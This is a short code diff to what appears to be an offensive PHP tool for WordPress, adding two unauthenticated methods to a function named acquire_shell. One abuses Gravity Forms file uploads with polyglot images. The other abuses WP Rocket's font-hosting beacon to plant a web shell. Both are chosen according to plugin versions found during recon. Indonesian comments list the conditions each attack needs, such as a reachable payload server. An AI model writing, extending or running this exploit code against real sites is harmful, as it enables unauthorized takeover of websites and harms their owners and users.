@@ -72,6 +72,18 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
              return try_activitypub($h, $opts, $uploadsUrl, $v !== null && version_compare($v, '9.4.3', '>'), $v);
          },
          'hint' => 'butuh plugin aktif + post komentar open + payload server ke-reach target (versi <= 9.4.3; atau --ap-url)'],
+        ['slug' => 'gravityforms', 'type' => 'gravityforms (form upload -> polyglot tmp/bulan)',
+         'fn' => function () use ($h, $shellName, $opts, $recon, $uploadsUrl) {
+             $v = $recon['plugins']['gravityforms']['version'] ?? null;
+             return try_gravityforms($h, $shellName, $opts, $uploadsUrl, $v !== null && version_compare($v, '3.2.1', '>'), $v);
+         },
+         'hint' => 'butuh halaman form GF + field File Upload (multifile = async; polyglot image mendarat, .php cuma kalau mimes site support)'],
+        ['slug' => 'wp-rocket', 'type' => 'wp-rocket (beacon font -> Host Fonts Locally)',
+         'fn' => function () use ($h, $shellName, $opts, $recon, $uploadsUrl) {
+             $v = $recon['plugins']['wp-rocket']['version'] ?? null;
+             return try_wprocket($h, $shellName, $opts, $uploadsUrl, $v !== null && version_compare($v, '3.24.1', '>'), $v);
+         },
+         'hint' => 'butuh auto_preload_fonts + host_fonts_locally ON + nonce beacon di halaman + payload TLS server ke-reach target (atau --wpr-url)'],
     ];
     foreach ($unauth as $m) {
         if (!isset($recon['plugins'][$m['slug']])) continue;
